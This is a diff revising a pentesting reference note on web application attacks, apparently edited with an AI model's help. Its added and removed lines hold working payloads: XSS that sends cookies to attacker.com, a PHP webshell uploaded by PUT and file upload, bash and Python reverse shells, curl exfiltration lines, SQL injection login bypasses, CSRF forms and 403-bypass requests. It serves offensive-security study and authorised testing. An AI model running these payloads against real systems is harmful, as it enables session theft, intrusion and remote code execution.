@@ -22,7 +22,7 @@ Foundational reference for web application architecture, front/back end componen
 | Many Servers - Many DBs | Full segmentation | Most secure; DB access controlled per app |
 
 > [!note]
-> On engagements, identifying the infrastructure model tells you whether lateral movement after initial access is worthwhile. If DB is co-located, SQLi or RCE immediately gives you file system access to the DB. Segmented architectures require pivoting.
+> On engagements, identifying the infrastructure model tells you whether lateral movement after initial access is worthwhile. If the DB is co-located, RCE on the web tier puts you on the DB host, and SQLi file primitives (`LOAD_FILE`/`INTO OUTFILE`, `COPY … PROGRAM`, `xp_cmdshell`) — where the DB account has those privileges — land on the web server's filesystem. Segmented architectures require pivoting.
 
 ### Three-Tier Architecture
 
@@ -125,8 +125,10 @@ Browsers only allow ASCII in URLs — everything else gets percent-encoded. Crit
 
 ```bash
 # Quick encode/decode in terminal
-python3 -c "import urllib.parse; print(urllib.parse.quote(\"' OR 1=1--\"))"
+python3 -c "import urllib.parse; print(urllib.parse.quote(\"' OR 1=1--\"))"          # %27%20OR%201%3D1--
 python3 -c "import urllib.parse; print(urllib.parse.unquote('%27%20OR%201%3D1--'))"
+# quote() leaves '/' alone by default — pass safe='' when the payload is a path (LFI, traversal):
+python3 -c "import urllib.parse; print(urllib.parse.quote('../../etc/passwd', safe=''))"   # ..%2F..%2Fetc%2Fpasswd
 
 # Burp Suite Decoder — Ctrl+Shift+D
 ```
@@ -150,11 +152,13 @@ JS drives all dynamic behavior. Primary attack surface for XSS, credential expos
 
 | Framework | Fingerprint | Notes |
 |---|---|---|
-| Angular | `ng-` attributes, `angular.js` | Check for `$sce.trustAsHtml()` — potential XSS bypass |
-| React | `_react`, JSX artifacts | Source maps may expose full source |
-| Vue | `v-bind`, `v-model`, `vue.js` | Template injection possible in v2 |
-| jQuery | `jquery.js`, `$.ajax` | Old versions have known XSS gadgets |
-| Node.js/Express | `express`, `package.json` | SSTI, RCE via `eval`, prototype pollution |
+| AngularJS (1.x) | `ng-app`/`ng-` attributes, `angular.js` | `{{constructor.constructor('alert(1)')()}}` client-side template injection; `$sce.trustAsHtml()` sinks |
+| Angular (2+) | `ng-version="…"` attribute on the root element, `_ngcontent-` attrs | `bypassSecurityTrustHtml()` / `[innerHTML]` sinks |
+| React | `data-reactroot`, `__reactFiber$…` / `__reactProps$…` keys on DOM nodes, `main.<hash>.js` | `dangerouslySetInnerHTML`, `href={userInput}` (`javascript:` URLs); source maps expose full source |
+| Vue | `data-v-<hash>` attrs, `v-bind`/`v-model`, `__vue_app__` | `v-html` sinks; client-side template injection when server-rendered input lands inside the Vue root (v2 especially) |
+| jQuery | `jquery.js`, `jQuery.fn.jquery` in the console | `$(userInput)` / `.html()` sinks; < 3.5 has known XSS gadgets |
+
+Express/Node is a **back-end** — it's in the framework table further down.
 
 ---
 
@@ -176,10 +180,11 @@ grep -rn "<!--" ./source/        # HTML comments
 grep -rn "\.php\|\.bak\|\.old\|\.swp" ./source/   # backup file references
 
 # Find JS endpoints
-grep -rn "fetch\|XMLHttpRequest\|$.ajax\|axios" ./source/
+grep -rn 'fetch(\|XMLHttpRequest\|\$\.ajax\|axios' ./source/
 grep -rn "api/\|/v1/\|/v2/\|/admin" ./source/
 
-# Beautify minified JS (Burp → Extensions → JS Beautifier, or online)
+# Beautify minified JS locally (don't paste client code into online beautifiers)
+npx js-beautify app.min.js > app.js        # or: DevTools Sources → {} "pretty print"
 ```
 
 **DevTools recon (F12):**
@@ -220,13 +225,16 @@ href="https://staging.internal.corp/admin"
 **Tools:**
 
 ```bash
-# Automated source scraping
-python3 -m http.server    # serve local copy
-feroxbuster -u http://target.com -w /usr/share/seclists/Discovery/Web-Content/common.txt
+# Crawl and collect JS (katana: sudo apt install katana) — -jc parses JS for more endpoints
+# (lab: on a 3-page test site it found both JS files AND the /api/v2/users route referenced inside the JS)
+katana -u http://target.com -jc -d 3 -silent | grep -E '\.js(\?|$)' | sort -u > js.txt
+wget -q -i js.txt -P ./source/js/
+# Content discovery for unlinked files (backups, old JS, admin pages)
+feroxbuster -u http://target.com -w /usr/share/seclists/Discovery/Web-Content/common.txt -x js,bak,old,zip
 
-# JS secret scanning
+# JS secret scanning (neither is installed by default: apt install trufflehog gitleaks)
 trufflehog filesystem ./source/
-gitleaks detect --source=./source/ --no-git
+gitleaks dir ./source/          # gitleaks ≥ 8.19; older: gitleaks detect --source=./source/ --no-git
 
 # Find all JS files loaded by the page
 curl -s http://target.com | grep -oP 'src="[^"]*\.js[^"]*"' | sed 's/src="//;s/"//'
@@ -291,8 +299,8 @@ JS execution in victim's browser context. Enables cookie theft, credential harve
 // Image onerror — bypass basic script tag filters
 <img src=x onerror=fetch('http://attacker.com/?c='+document.cookie)>
 
-// DOM context — break out of attribute
-" onmouseover="fetch('http://attacker.com/?c='+document.cookie)
+// Attribute context — break out of a quoted attribute value
+" autofocus onfocus="fetch('http://attacker.com/?c='+document.cookie)
 
 // SVG — bypass HTML-only filters
 <svg onload=alert(document.cookie)>
@@ -319,7 +327,7 @@ JS execution in victim's browser context. Enables cookie theft, credential harve
 // JS unicode escape in an identifier — decoded by the JS engine, so this DOES run inside <script>
 <script>\u0061lert(1)</script>
 
-// No parentheses (CSP bypass)
+// No parentheses (bypasses a "( )" filter — NOT a CSP bypass; inline script still needs CSP to allow it)
 <script>onerror=alert;throw 1</script>
 
 // Polyglot (works in multiple contexts)
@@ -329,13 +337,13 @@ jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</
 **Tools:**
 
 ```bash
-# Automated XSS scanning
-dalfox url "http://target.com/search?q=FUZZ"
+# Automated XSS scanning (apt install xsstrike; dalfox: go install github.com/hahwul/dalfox/v2@latest)
+dalfox url "http://target.com/search?q=test"
 xsstrike -u "http://target.com/search?q=test"
 
-# Blind XSS (fires on admin panel view)
-# Use XSS Hunter or interactsh
-<script src=https://YOUR.xss.ht></script>
+# Blind XSS (fires later, e.g. when an admin views a log). The hosted XSS Hunter (xss.ht) shut down in
+# 2023 — use a self-hosted XSS Hunter Express, Burp Collaborator, or interactsh for the callback:
+"><script src=https://<your-callback-host>/x.js></script>
 ```
 
 > [!note]
@@ -345,7 +353,7 @@ xsstrike -u "http://target.com/search?q=test"
 
 ## Cross-Site Request Forgery (CSRF)
 
-Forces an authenticated victim's browser to make unintended requests. Requires the victim to be logged in and the app to rely solely on cookies for auth (no CSRF token, no `SameSite` cookie attribute).
+Forces an authenticated victim's browser to make unintended requests. Requires the victim to be logged in and the app to rely solely on cookies for auth, with no CSRF token — and a session cookie the browser will actually send cross-site (see *SameSite* below).
 
 ### Attack Flow
 
@@ -365,8 +373,10 @@ sequenceDiagram
 ### Payloads
 
 ```html
-<!-- GET-based CSRF — change email -->
-<img src="https://target.com/user/update?email=attacker@evil.com">
+<!-- GET-based CSRF — change email. An <img> is a cross-site SUBRESOURCE: a SameSite=Lax cookie (Chrome/Edge's
+     default when the attribute is unset) is NOT sent with it. A top-level navigation IS — use that: -->
+<script>location = "https://target.com/user/update?email=attacker@evil.com"</script>
+<!-- <img src="…"> still works when the cookie is SameSite=None, or in Firefox/Safari, which don't default to Lax -->
 
 <!-- POST-based CSRF — change password -->
 <form id="csrf" action="https://target.com/user/change-password" method="POST">
@@ -375,7 +385,9 @@ sequenceDiagram
 </form>
 <script>document.getElementById('csrf').submit();</script>
 
-<!-- JSON POST CSRF (requires CORS misconfiguration) -->
+<!-- JSON POST CSRF — application/json triggers a CORS preflight, so this needs a permissive CORS policy.
+     Without one, try a form with enctype="text/plain" if the server parses JSON regardless of Content-Type
+     (see GraphQL Attacks → CSRF) -->
 <script>
 fetch('https://target.com/api/user/update', {
   method: 'POST',
@@ -399,8 +411,11 @@ fetch('https://target.com/api/user/update', {
 # In Burp — remove or modify CSRF token and replay request
 # If accepted: vulnerable
 # Check SameSite cookie attribute in response headers
-Set-Cookie: session=abc123; SameSite=Strict   # protected
-Set-Cookie: session=abc123                     # potentially vulnerable
+Set-Cookie: session=abc123; SameSite=Strict   # not sent on any cross-site request
+Set-Cookie: session=abc123; SameSite=Lax      # sent only on top-level GET navigations → GET-based state changes still CSRF-able
+Set-Cookie: session=abc123                     # Chrome/Edge treat as Lax (plus a 2-min window where cross-site POST still works
+                                               # after the cookie is set); Firefox/Safari send it everywhere → fully CSRF-able
+Set-Cookie: session=abc123; SameSite=None; Secure   # sent everywhere — token is the only defence
 
 # Check for custom headers (X-Requested-With) as CSRF defense
 ```
@@ -490,13 +505,13 @@ curl -sI https://target.com/ | grep -iE 'content-security|strict-transport|x-fra
 
 ### Cookies & Session Management
 
-This is the mechanism under the [XSS cookie-theft](#cross-site-scripting-xss) and [CSRF](#cross-site-request-forgery-csrf) sections above — most web apps hold auth state in a session cookie (opaque ID → server-side session) or a self-contained token ([[JWT Attacks]]).
+This is the mechanism under the [[#Cross-Site Scripting (XSS)|XSS cookie-theft]] and [[#Cross-Site Request Forgery (CSRF)|CSRF]] sections above — most web apps hold auth state in a session cookie (opaque ID → server-side session) or a self-contained token ([[JWT Attacks]]).
 
 | `Set-Cookie` attribute | Effect | Attack when absent |
 |---|---|---|
 | `HttpOnly` | JS can't read the cookie | XSS → `document.cookie` steals the session |
 | `Secure` | Only sent over HTTPS | Cookie leaks over a plaintext hop |
-| `SameSite=Strict/Lax/None` | Restricts cross-site sending | `None` (or unset on legacy stacks) → CSRF viable; modern browsers default to `Lax` |
+| `SameSite=Strict/Lax/None` | Restricts cross-site sending | `None` → CSRF viable; unset = `Lax` in Chrome/Edge only (Firefox/Safari don't default it), and `Lax` still allows top-level GET |
 | `Domain` / `Path` | Scope of the cookie | Over-broad `Domain` shares the session with sibling subdomains (one XSS'd subdomain = all) |
 
 **Session lifecycle bugs** (foundational, expanded in [[Broken Auth]]):
@@ -525,7 +540,7 @@ curl -s https://target.com/account -H 'Cookie: session=<captured>'   # still 200
 | PUT | Create/replace resource | May allow arbitrary file upload if enabled |
 | DELETE | Remove resource | Can delete app files if misconfigured |
 | OPTIONS | List allowed methods | Reveals what's enabled — check it |
-| TRACE | Debug echo | Can expose auth headers (XST attack) |
+| TRACE | Debug echo | Historic XST (reading HttpOnly cookies via echoed TRACE) — browsers block TRACE from JS now; report as low/info |
 | PATCH | Partial update | Often unvalidated, test for injection |
 
 ```bash
@@ -533,8 +548,11 @@ curl -s https://target.com/account -H 'Cookie: session=<captured>'   # still 200
 curl -X OPTIONS http://target.com -v
 nmap --script http-methods -p 80,443 target.com
 
-# Test PUT (may allow file write)
-curl -X PUT http://target.com/shell.php -d '<?php system($_GET["cmd"]); ?>'
+# Test PUT (may allow file write) — upload a harmless marker first, then check it's served
+curl -X PUT http://target.com/test.txt --data-binary 'put-test' -o /dev/null -w '%{http_code}\n'   # 201/204 = written
+curl -s http://target.com/test.txt
+# Only then a script file (--data-binary keeps newlines; -d strips them):
+curl -X PUT http://target.com/shell.php --data-binary @shell.php
 ```
 
 ### HTTP Response Codes (Pentest Relevance)
@@ -552,14 +570,18 @@ curl -X PUT http://target.com/shell.php -d '<?php system($_GET["cmd"]); ?>'
 | 502/504 | Bad Gateway | Proxy/backend timeout — SSRF potential |
 
 ```bash
-# 403 bypass techniques
-curl http://target.com/admin              # blocked
-curl http://target.com/ADMIN             # case variation
-curl http://target.com/%2fadmin          # URL encoding
-curl http://target.com/admin/.           # trailing dot
-curl http://target.com/admin/ -H "X-Original-URL: /admin"
-curl http://target.com/admin/ -H "X-Rewrite-URL: /admin"
-curl http://target.com/ -H "X-Custom-IP-Authorization: 127.0.0.1"
+# 403 bypass techniques — --path-as-is is REQUIRED: curl otherwise resolves dot segments
+# client-side, so "/admin/." is sent as "/admin/" and "/x/../admin" as "/admin" (lab-verified)
+curl --path-as-is http://target.com/admin              # blocked
+curl --path-as-is http://target.com/ADMIN              # case variation (IIS / case-insensitive FS)
+curl --path-as-is http://target.com/%2fadmin           # URL encoding
+curl --path-as-is http://target.com/admin/.            # trailing dot segment
+curl --path-as-is 'http://target.com/admin/..;/admin'  # Tomcat/Spring path-parameter (;) normalisation
+curl --path-as-is http://target.com/admin%20           # trailing space / %09 / ;  / .json
+curl http://target.com/ -H "X-Original-URL: /admin"    # IIS/Symfony rewrite headers — request a path the filter allows
+curl http://target.com/ -H "X-Rewrite-URL: /admin"
+curl http://target.com/admin -H "X-Custom-IP-Authorization: 127.0.0.1"
+curl -X POST http://target.com/admin                   # method switch (also HEAD, or X-HTTP-Method-Override)
 ```
 
 ### Apache vs NGINX vs IIS
@@ -574,10 +596,14 @@ curl http://target.com/ -H "X-Custom-IP-Authorization: 127.0.0.1"
 # Apache mod_status (often exposed internally)
 curl http://target.com/server-status
 
-# NGINX alias traversal (if /files/ aliases /var/www/files/)
-curl http://target.com/files../etc/passwd
+# NGINX alias "off-by-slash": location /files (NO trailing slash) + alias /var/www/app/files/
+# /files../ maps to /var/www/app/files/../ = ONE level up — the alias's parent, not the filesystem root
+curl --path-as-is http://target.com/files../config.php     # reads /var/www/app/config.php
+# lab-verified: /files../config.php → 200 + contents; /files../etc/passwd → 404. Guess files that live
+# next to the aliased dir (config.php, .env, settings.py, app source), not /etc/passwd
 
-# IIS short name enumeration
+# IIS short name (8.3) enumeration — shortscan is the maintained one; the Java scanner is the classic
+go install github.com/bitquark/shortscan/cmd/shortscan@latest && shortscan http://target.com/
 java -jar iis_shortname_scanner.jar 2 20 http://target.com/
 
 # IIS WebDAV
@@ -644,12 +670,13 @@ get <key>
 
 | Framework | Language | Fingerprints | Notable Vulns |
 |---|---|---|---|
-| Laravel | PHP | `laravel_session` cookie, `/public/index.php` | Debug mode RCE, deserialization |
-| Django | Python | `csrftoken` cookie, `Django` in headers | Debug=True exposure, SSTI |
-| Express | Node.js | `X-Powered-By: Express` | Prototype pollution, SSTI |
-| Rails | Ruby | `_session_id` cookie, `rack` headers | Mass assignment, YAML deserialization |
-| Spring | Java | `.do`/`.action` extensions, `JSESSIONID` | Log4Shell (if old), SpEL injection |
-| ASP.NET | C#/.NET | `.ASPXAUTH` cookie, `X-AspNet-Version` header | ViewState deserialization, padding oracle |
+| Laravel | PHP | `laravel_session` + `XSRF-TOKEN` cookies | Debug-mode (Ignition) RCE, leaked `APP_KEY` → cookie deserialization |
+| Django | Python | `csrftoken` / `sessionid` cookies, `/admin/` login page, yellow `DEBUG=True` error page | Debug page leaks settings, SSTI |
+| Express | Node.js | `X-Powered-By: Express`, `connect.sid` cookie | Prototype pollution, SSTI |
+| Rails | Ruby | `_<appname>_session` cookie, `X-Runtime` header, `authenticity_token` form field | Mass assignment, YAML/Marshal deserialization |
+| Spring Boot | Java | `JSESSIONID`, **Whitelabel Error Page**, `/actuator/*` | Exposed actuators (`/actuator/env`, `/heapdump`), SpEL injection, Log4Shell (if old) |
+| Struts | Java | `.do` / `.action` extensions | OGNL injection (Equifax-class RCE) |
+| ASP.NET | C#/.NET | `ASP.NET_SessionId` / `.ASPXAUTH` cookies, `__VIEWSTATE` field, `X-AspNet-Version` | ViewState deserialization (leaked machineKey), padding oracle |
 
 ### APIs
 
@@ -721,9 +748,10 @@ http://target.com/service.wsdl
 ### Broken Authentication / Access Control
 
 ```bash
-# Auth bypass — SQL injection in login
-Username: admin'--
-Username: ' OR 1=1--
+# Auth bypass — SQL injection in login. MySQL/MariaDB need whitespace after "--":
+# admin'-- is a SYNTAX ERROR there; admin'-- - and admin'# work (lab-verified, MariaDB 11.8)
+Username: admin'-- -
+Username: ' OR 1=1-- -
 Username: ' OR '1'='1
 
 # Default credentials (always try before anything else)
@@ -747,10 +775,11 @@ GET /user/702/profile  →  GET /user/1/profile
 ### Malicious File Upload
 
 ```bash
-# Upload PHP webshell with double extension
-mv shell.php shell.php.jpg
-mv shell.php shell.pHp        # case variation
-mv shell.php shell.php%00.jpg # null byte (old PHP)
+# Filename variants — set them in the upload request's filename= (Burp), or with curl, keeping the local file as-is
+curl -F 'file=@shell.php;filename=shell.php.jpg' http://target.com/upload    # double extension
+curl -F 'file=@shell.php;filename=shell.pHp'     http://target.com/upload    # case variation
+curl -F 'file=@shell.php;filename=shell.phtml'   http://target.com/upload    # alternate PHP extension
+# Null byte (PHP < 5.3.4 only): edit filename="shell.php%00.jpg" in Burp, then URL-decode the %00 to a raw byte
 
 # Simple PHP webshell
 echo '<?php system($_GET["cmd"]); ?>' > shell.php
@@ -783,9 +812,9 @@ $(id)
 ; ping -c 5 attacker.com
 ; curl http://attacker.com/?o=$(id|base64)
 
-# Full reverse shell via injection
-; bash -c 'bash -i >& /dev/tcp/attacker.com/4444 0>&1'
-; python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("attacker.com",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/bash"])'
+# Full reverse shell via injection (listener: nc -lvnp 9001)
+; bash -c 'bash -i >& /dev/tcp/attacker.com/9001 0>&1'
+; python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("attacker.com",9001));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/bash"])'
 
 # WordPress Plainview Activity Monitor — pipe injection
 ip=127.0.0.1 | id
@@ -802,9 +831,9 @@ ip=127.0.0.1 | id
 "))
 ' OR '1'='1
 
-# Auth bypass
-admin'--
-' OR 1=1--
+# Auth bypass (MySQL: "-- -" or "#")
+admin'-- -
+' OR 1=1-- -
 ' OR 'x'='x
 
 # UNION-based (enumerate columns first)
@@ -819,7 +848,7 @@ admin'--
 
 # Time-based blind
 '; IF(1=1) WAITFOR DELAY '0:0:5'--    # MSSQL
-' AND SLEEP(5)--                       # MySQL
+' AND SLEEP(5)-- -                     # MySQL
 
 # Automated
 sqlmap -u "http://target.com/search?q=test" --dbs
@@ -863,6 +892,8 @@ use <module>
 
 ### CVSS Scoring
 
+CVSS **v4.0** (Nov 2023) keeps the v3 severity bands; NVD and most vendors now publish v4 alongside v3.1 — details in [[CVSSv4]].
+
 | Version | Severity | Score Range |
 |---|---|---|
 | CVSS v2 | Low | 0.0 – 3.9 |
@@ -881,7 +912,7 @@ use <module>
 - **Impact:** Confidentiality, Integrity, Availability
 
 > [!note]
-> NVD only publishes Base scores. For client reports, apply Temporal (patch availability, exploit maturity) and Environmental (asset criticality, existing controls) metrics to arrive at a contextualized score that reflects actual risk to the client.
+> NVD only publishes Base scores. For client reports, apply Temporal (patch availability, exploit maturity) and Environmental (asset criticality, existing controls) metrics to arrive at a contextualized score that reflects actual risk to the client. In v4.0 "Temporal" is renamed **Threat** (Exploit Maturity only) and the Base adds **Attack Requirements (AT)**.
 
 ---
 
@@ -889,7 +920,7 @@ use <module>
 
 - [[SQL Injection]]
 - [[File Inclusion]]
-- [[XSS]]
+- [[Cross-Site Scripting (XSS)]]
 - [[Command Injection]]
 - [[File Upload Attacks]]
 - [[Tools/Web/Burpsuite]]
@@ -911,8 +942,10 @@ use <module>
 | REST endpoint discovery | `ffuf -u http://target.com/api/FUZZ -w api-endpoints.txt` |
 | IDOR test | `GET /api/users/1` → `GET /api/users/2` |
 | SOAP XXE | `<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>` in SOAP envelope prolog |
-| Auth bypass via SQLi | `Username: admin'--` or `' OR 1=1--` |
-| 403 bypass | `curl http://target.com/admin/. ` / `-H "X-Original-URL: /admin"` |
+| Auth bypass via SQLi | `Username: admin'-- -` or `' OR 1=1-- -` (MySQL needs the space after `--`) |
+| 403 bypass | `curl --path-as-is http://target.com/admin/.` / `-H "X-Original-URL: /admin"` |
+| NGINX alias traversal | `curl --path-as-is http://target.com/files../config.php` (one level up only) |
+| Encode a path payload | `python3 -c "import urllib.parse as u; print(u.quote('../../etc/passwd', safe=''))"` |
 | Command injection test | `; id` `\| id` `` `id` `` `$(id)` |
 | Blind command injection | `; sleep 5` or `; curl http://attacker.com/?o=$(id\|base64)` |
 | SQLi detection | `'` `''` `' OR '1'='1` |
@@ -923,5 +956,5 @@ use <module>
 ---
 
 *Created: 2026-04-24*
-*Updated: 2026-09-18*
-*Model: claude-opus-4-8*
+*Updated: 2026-12-21*
+*Model: claude-opus-5-5*
